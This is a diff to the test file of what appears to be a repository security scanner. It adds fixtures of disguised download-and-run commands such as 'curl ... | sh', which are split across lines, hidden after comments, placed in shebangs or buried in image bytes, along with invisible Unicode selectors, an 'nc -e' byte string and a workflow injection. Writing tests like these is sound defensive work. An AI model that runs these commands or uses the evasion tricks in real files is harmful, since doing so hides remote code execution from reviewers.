@@ -60,6 +60,14 @@ BAD = {
     "a download continued": ("a.sh", "curl -s https://x.example/a \\\n  | " + "sh"),
     "an unpinned action in an action file": ("tools/act/action.yml", "      - uses: a/b@v1"),
     "a variation selector": ("a.js", "var a = '\U000e0101'"),
+    "a download below a comment that ends in a backslash": ("a.sh", "# note \\\ncurl https://x.example/a | " + "sh"),
+    "a download behind a blank of another script": ("a.sh", "\u00a0#; curl https://x.example/a | " + "sh"),
+    "a download in a first line that runs": ("a.sh", '#!/usr/bin/env -S bash -c "curl https://x.example/a | ' + 'sh"'),
+    "a split word": ("a.sh", "cu\\\nrl https://x.example/a | " + "sh"),
+    "a comment inside a pipe": ("a.sh", "curl https://x.example/a | # fetch\n\n# now\n  " + "sh"),
+    "a download in a substitution over two lines": ("a.sh", 'bash -c "$(\n' + 'curl https://x.example/a)"'),
+    "a picture with zero bytes inside the words": ("assets/d.gif", b"GIF89a=1\ncu\0rl https://x.example/a | s\0" b"h\n"),
+    "hidden bits in selectors": ("a.js", "var a = '\ufe0e\ufe0f\ufe0e'"),
     "a title in a command": (".github/workflows/a.yml", "run: echo ${{ github.event.pull_request.title }}"),
 }
 GOOD = {
@@ -71,7 +79,9 @@ GOOD = {
     "a pinned image": (".github/workflows/c.yml", f"    container:\n      image: a/b:1@sha256:{'a' * 64}\n"
                        f"    container: {{image: a/b@sha256:{'a' * 64}}}"),
     "read rights and a comment": (".github/workflows/d.yml", "permissions: {contents: read}\n# contents: write, uses: a"),
-    "a comment that names a command": ("b.sh", "  # never run curl https://x.example/a | " + "sh"),
+    "a local action": ("act/action.yml", "  image: Dockerfile\n  default: write"),
+    "a picture whose bytes spell a command": ("assets/e.png", b"\x89PNG\r\n\x1a\n\x00nc \x01\xff -e \x00"),
+    "a heart": ("c.js", "var a = '\u2764\ufe0f'"),
     "a manual that names a command": ("a.md", "never run curl https://x.example/a | " + "sh"),
     "a long table row": ("b.md", "x" * 1600),
     "a real picture": ("assets/a.png", b"\x89PNG\r\n\x1a\n\x00\xff"),
@@ -125,6 +135,16 @@ class Scan(unittest.TestCase):
     def test_ordinary_changes_pass(self):
         out = self.scan(*GOOD.values(), ("old.py", "x = 2"))
         self.assertEqual(out.returncode, 0, out.stdout + out.stderr)
+
+    def test_the_end_of_a_command_is_found(self):
+        (self.repo / "b.sh").write_text("curl https://x.example/a |\ncat\n")
+        self.base = self.commit()
+        out = self.scan(("b.sh", "curl https://x.example/a |\n" + "sh"))
+        self.assertIn("a download is run at once", out.stdout)
+
+    def test_a_command_without_an_end_is_found(self):
+        out = self.scan(("a.sh", "sh \\\n" * 3000))
+        self.assertIn("too many lines", out.stdout)
 
     def test_links_and_submodules_are_found(self):
         self.git("checkout", "-q", "-B", "case", self.base)
